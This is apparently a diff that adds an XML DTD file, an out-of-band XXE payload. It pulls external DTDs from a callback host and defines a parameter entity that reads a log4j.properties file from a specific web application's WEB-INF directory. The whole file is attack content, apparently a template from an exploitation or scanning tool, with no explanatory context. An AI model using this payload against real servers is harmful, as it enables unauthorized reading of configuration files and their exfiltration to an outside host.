@@ -1,0 +1,7 @@
+<!ENTITY % before SYSTEM "http://arh7.callback.red/i030-t2-dtd-before-17ab69">
+%before;
+<!ENTITY emptyrel "">
+<!ENTITY % f SYSTEM "file:///D:/ezwebapp/webapps/defaultroot/WEB-INF/classes/log4j.properties">
+<!ENTITY frag "%f;">
+<!ENTITY % after SYSTEM "http://arh7.callback.red/i030-t2-dtd-after-17ab69">
+%after;
